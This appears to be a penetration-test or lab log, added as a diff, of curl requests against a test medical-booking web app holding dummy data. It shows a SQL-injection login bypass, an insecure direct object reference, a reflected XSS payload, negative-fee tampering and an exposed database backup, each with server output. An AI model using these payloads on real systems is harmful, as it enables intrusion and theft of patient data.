@@ -1,0 +1,38 @@
+$ curl -sI http://10.10.20.10/login.php
+HTTP/1.1 200 OK
+Date: Wed, 30 Dec 2026 17:09:16 GMT
+Server: Apache/2.4.58 (Ubuntu)
+Set-Cookie: PHPSESSID=7r27p9gtpi8l80clv62qkicaps; path=/
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Content-Type: text/html; charset=UTF-8
+
+
+$ curl -s -D- -o /dev/null -d u=admin' --&p=x http://10.10.20.10/login.php
+HTTP/1.1 302 Found
+Date: Wed, 30 Dec 2026 17:09:16 GMT
+Server: Apache/2.4.58 (Ubuntu)
+Set-Cookie: PHPSESSID=e0ikbuhb69hamm0dqg94sjovbk; path=/
+Expires: Thu, 19 Nov 1981 08:52:00 GMT
+Cache-Control: no-store, no-cache, must-revalidate
+Pragma: no-cache
+Location: report.php?id=1
+Content-Length: 0
+Content-Type: text/html; charset=UTF-8
+
+
+$ curl -s -c /tmp/c -o /dev/null -d u=ravi&p=ravi@123 http://10.10.20.10/login.php
+
+$ curl -s -b /tmp/c http://10.10.20.10/report.php?id=2
+<h2>Medical report</h2><p>Logged in as user 2</p><p>DUMMY report: Meena - ECG review</p>
+$ curl -s http://10.10.20.10/search.php?q=<script>alert(1)</script>
+<h2>Find a doctor</h2><p>Results for: <script>alert(1)</script></p>
+
+$ curl -s -d date=2001-01-01&fee=-500 http://10.10.20.10/book.php
+<h2>Book appointment</h2><form method="post">Date <input name="date" type="date"> <input type="hidden" name="fee" value="500"> <button>Book</button></form><p>Appointment CONFIRMED for 2001-01-01 fee Rs.-500</p>
+
+$ curl -s http://10.10.20.10/backup/db.sql
+-- DUMMY backup
+INSERT INTO users VALUES(1,'admin','admin','admin');
+
